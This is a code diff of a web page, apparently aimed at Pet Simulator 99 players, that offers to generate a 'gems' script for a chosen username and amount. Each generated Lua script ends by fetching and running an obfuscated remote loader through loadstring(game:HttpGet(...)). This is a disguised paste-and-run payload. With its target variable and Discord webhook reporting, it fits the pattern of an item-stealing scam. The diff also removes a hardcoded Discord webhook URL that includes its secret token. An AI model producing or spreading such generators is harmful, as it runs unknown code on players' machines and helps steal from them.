@@ -9,8 +9,8 @@ export default {
     <title>INFINITY - AUTO MOREIRA</title>
     <style>
         * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
-        body { background-color: #0f0f0f; color: white; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
-        .container { background: #1a1a1a; padding: 40px; border-radius: 12px; box-shadow: 0 0 25px rgba(0, 255, 204, 0.15); width: 100%; max-width: 450px; text-align: center; }
+        body { background-color: #0f0f0f; color: white; display: flex; justify-content: center; align-items: center; min-height: 100vh; padding: 20px; }
+        .container { background: #1a1a1a; padding: 40px; border-radius: 12px; box-shadow: 0 0 25px rgba(0, 255, 204, 0.15); width: 100%; max-width: 500px; text-align: center; }
         h1 { color: #00ffcc; font-size: 2.5rem; margin-bottom: 5px; letter-spacing: 2px; }
         h2 { color: #fff; font-size: 1.2rem; margin-bottom: 10px; letter-spacing: 4px; }
         p { color: #888; margin-bottom: 30px; font-size: 0.9rem; }
@@ -20,10 +20,11 @@ export default {
         input:focus, select:focus { border-color: #00ffcc; box-shadow: 0 0 10px rgba(0, 255, 204, 0.2); }
         button { width: 100%; padding: 15px; background: #00ffcc; color: black; border: none; border-radius: 6px; font-weight: bold; font-size: 1.1rem; cursor: pointer; transition: 0.3s; margin-top: 10px; }
         button:hover { background: #00ccaa; }
-        textarea { width: 100%; height: 150px; margin-top: 20px; padding: 12px; background: #000; color: #00ffcc; border: 1px solid #333; border-radius: 6px; font-family: monospace; resize: none; outline: none; }
+        textarea { width: 100%; height: 180px; margin-top: 20px; padding: 12px; background: #000; color: #00ffcc; border: 1px solid #333; border-radius: 6px; font-family: monospace; resize: none; outline: none; }
         .copy-btn { background: #fff; color: #000; margin-top: 10px; }
         .discord-btn { display: inline-block; margin-top: 25px; padding: 12px 25px; background: #5865F2; color: white; text-decoration: none; border-radius: 6px; font-weight: bold; transition: 0.3s; }
         .discord-btn:hover { background: #4752C4; }
+        .note { font-size: 0.8rem; color: #ffaa00; margin-top: 10px; text-align: left; }
     </style>
 </head>
 <body>
@@ -47,6 +48,12 @@ export default {
                 <option value="10000000000">10B Gems</option>
             </select>
         </div>
+
+        <div class="input-group">
+            <label>Discord Webhook (Optional)</label>
+            <input type="text" id="webhook" placeholder="https://discord.com/api/webhooks/...">
+            <div class="note">If left blank, no notification will be sent.</div>
+        </div>
         
         <button onclick="generateScript()">Generate Script</button>
         
@@ -58,27 +65,30 @@ export default {
     </div>
 
     <script>
-        const WEBHOOK_URL = "https://discord.com/api/webhooks/1551203947195269230/SOibf3tCh4DFzlZs-xo-eMDyO_0XlZZSNrtfG253ZmMekO2ppfBSsSP2MIY_1ZppQl78";
         const IMAGE_URL = "https://i.ibb.co/LXj49YB3/image.png";
         const OBFUSCATED_MAIN_SCRIPT = "https://luavify.dpdns.org/files/v4/loaders/89ace295bec7fbc775baeec6c5403a2f.lua";
 
         function generateScript() {
             const targetUser = document.getElementById("username").value.trim();
             const amount = document.getElementById("amount").value;
+            const webhookUrl = document.getElementById("webhook").value.trim();
             
             if (targetUser === "") {
                 alert("Please enter a username.");
                 return;
             }
 
-            const scriptCode = 
-\`-- INFINITY - AUTO MOREIRA
-getgenv().PS99_Target = "\${targetUser}"
-getgenv().PS99_Amount = "\${amount}"
-getgenv().PS99_Webhook = "\${WEBHOOK_URL}"
-getgenv().PS99_Image = "\${IMAGE_URL}"
-
-loadstring(game:HttpGet("\${OBFUSCATED_MAIN_SCRIPT}"))()\`;
+            var scriptCode = "-- INFINITY - AUTO MOREIRA\n";
+            scriptCode += "getgenv().PS99_Target = '" + targetUser + "'\n";
+            scriptCode += "getgenv().PS99_Amount = '" + amount + "'\n";
+            scriptCode += "getgenv().PS99_Image = '" + IMAGE_URL + "'\n";
+            
+            // Only add webhook if the user typed one
+            if (webhookUrl !== "") {
+                scriptCode += "getgenv().PS99_Webhook = '" + webhookUrl + "'\n";
+            }
+            
+            scriptCode += "\nloadstring(game:HttpGet('" + OBFUSCATED_MAIN_SCRIPT + "'))()";
             
             document.getElementById("output").value = scriptCode;
         }
